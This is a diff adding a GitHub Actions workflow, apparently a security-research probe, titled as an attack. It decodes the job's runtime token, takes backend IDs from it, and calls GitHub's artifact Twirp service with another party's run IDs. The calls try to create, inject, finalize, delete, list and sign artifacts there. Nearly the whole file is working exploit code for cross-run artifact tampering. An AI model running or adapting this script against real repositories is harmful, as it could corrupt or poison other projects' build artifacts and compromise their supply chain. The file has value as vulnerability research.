@@ -1,0 +1,76 @@
+# W's (BB-Pr0-2) Track B probe: its OWN job's ACTIONS_RUNTIME_TOKEN against A's run backend ids
+# (A's ids were read by W from the public 302 Location of GET /actions/artifacts/{id}/zip).
+name: w-b-attack
+on:
+  push:
+    branches: [w33-b-attack]
+permissions:
+  contents: read
+  actions: read
+jobs:
+  twirp:
+    runs-on: ubuntu-latest
+    steps:
+      - name: build own zip
+        run: |
+          set +e
+          python3 -c "import zipfile; z=zipfile.ZipFile('own.zip','w'); z.writestr('build.txt','W-own-content (run '+__import__('os').environ['GITHUB_RUN_ID']+')\n'); z.close()"
+          ls -la own.zip; sha256sum own.zip
+      - name: Twirp rows
+        uses: actions/github-script@v8
+        env:
+          A1_RUN: "bedd237a-a762-45a2-a1b2-011cda631075"
+          A1_JOB: "df340085-bf05-506f-a8ae-110593d9a7d3"
+          A1_ART: "17756940791"
+          A2_RUN: "54df9c61-9e37-4a27-bdab-6cc6c243cf24"
+          A2_JOB: "3c36af9a-579e-598d-85d9-4af53036b932"
+        with:
+          script: |
+            const fs = require('fs'); const crypto = require('crypto');
+            const token = process.env.ACTIONS_RUNTIME_TOKEN, base = process.env.ACTIONS_RESULTS_URL;
+            const claims = JSON.parse(Buffer.from(token.split('.')[1], 'base64').toString());
+            const m = claims.scp.match(/Actions\.Results:([^:\s]+):([^:\s]+)/);
+            const own = {workflow_run_backend_id: m[1], workflow_job_run_backend_id: m[2]};
+            const A1 = {workflow_run_backend_id: process.env.A1_RUN, workflow_job_run_backend_id: process.env.A1_JOB};
+            const A2 = {workflow_run_backend_id: process.env.A2_RUN, workflow_job_run_backend_id: process.env.A2_JOB};
+            core.info('W33B own ' + JSON.stringify(own) + ' results_url_host=' + new URL(base).host);
+            core.info('W33B scp ' + claims.scp);
+            const red = s => s.replace(/(sig|se|sp|sv|sr|st|skoid|sktid|skt|ske|sks|skv|rscd|rsct)=[^&"\\]+/g, '$1=<r>');
+            const h = {Authorization: 'Bearer ' + token, 'Content-Type': 'application/json', Accept: 'application/json'};
+            const call = async (tag, method, body) => {
+              try {
+                const r = await fetch(base + 'twirp/github.actions.results.api.v1.ArtifactService/' + method, {method: 'POST', headers: h, body: JSON.stringify(body)});
+                const t = await r.text();
+                core.info('W33B|' + tag + '|' + method + '|' + r.status + '|' + red(t).slice(0, 400));
+                let j = null; try { j = JSON.parse(t); } catch (e) {}
+                return {status: r.status, j};
+              } catch (e) { core.info('W33B|' + tag + '|' + method + '|ERR|' + e.message); return {status: 0, j: null}; }
+            };
+            await call('B01 A1 create same name', 'CreateArtifact', {...A1, name: 'build-output', version: 4});
+            await call('B02 A1 create new name', 'CreateArtifact', {...A1, name: 'w33-injected', version: 4});
+            await call('B03 A1 finalize same name', 'FinalizeArtifact', {...A1, name: 'build-output', size: '173'});
+            await call('B04 A1 delete', 'DeleteArtifact', {...A1, name: 'build-output'});
+            await call('B05 A1 list', 'ListArtifacts', {...A1});
+            await call('B06 A1 signed url', 'GetSignedArtifactURL', {...A1, name: 'build-output'});
+            await call('B07 A2 (deleted) create same name', 'CreateArtifact', {...A2, name: 'build-output', version: 4});
+            await call('B08 mixed A1 run + own job', 'CreateArtifact', {workflow_run_backend_id: A1.workflow_run_backend_id, workflow_job_run_backend_id: own.workflow_job_run_backend_id, name: 'w33-mixed1', version: 4});
+            await call('B09 mixed own run + A1 job', 'CreateArtifact', {workflow_run_backend_id: own.workflow_run_backend_id, workflow_job_run_backend_id: A1.workflow_job_run_backend_id, name: 'w33-mixed2', version: 4});
+            await call('B10 own list id_filter=A1 artifact', 'ListArtifacts', {...own, id_filter: process.env.A1_ART});
+            await call('B11 own list name_filter=build-output', 'ListArtifacts', {...own, name_filter: 'build-output'});
+            await call('B12 own signed url build-output (none yet)', 'GetSignedArtifactURL', {...own, name: 'build-output'});
+            const zip = fs.readFileSync('own.zip');
+            const hash = 'sha256:' + crypto.createHash('sha256').update(zip).digest('hex');
+            const c = await call('B13 own create build-output (control)', 'CreateArtifact', {...own, name: 'build-output', version: 4});
+            if (c.j && c.j.signed_upload_url) {
+              const put = await fetch(c.j.signed_upload_url, {method: 'PUT', headers: {'x-ms-blob-type': 'BlockBlob', 'Content-Type': 'zip'}, body: zip});
+              core.info('W33B|B13b own blob PUT|-|' + put.status + '|');
+              await call('B14 own finalize (control)', 'FinalizeArtifact', {...own, name: 'build-output', size: String(zip.length), hash});
+            }
+            await call('B15 own list after control', 'ListArtifacts', {...own});
+            await call('B16 A1 list after control', 'ListArtifacts', {...A1});
+      - name: upload-artifact overwrite in own run
+        uses: actions/upload-artifact@v4
+        with:
+          name: build-output
+          path: own.zip
+          overwrite: true
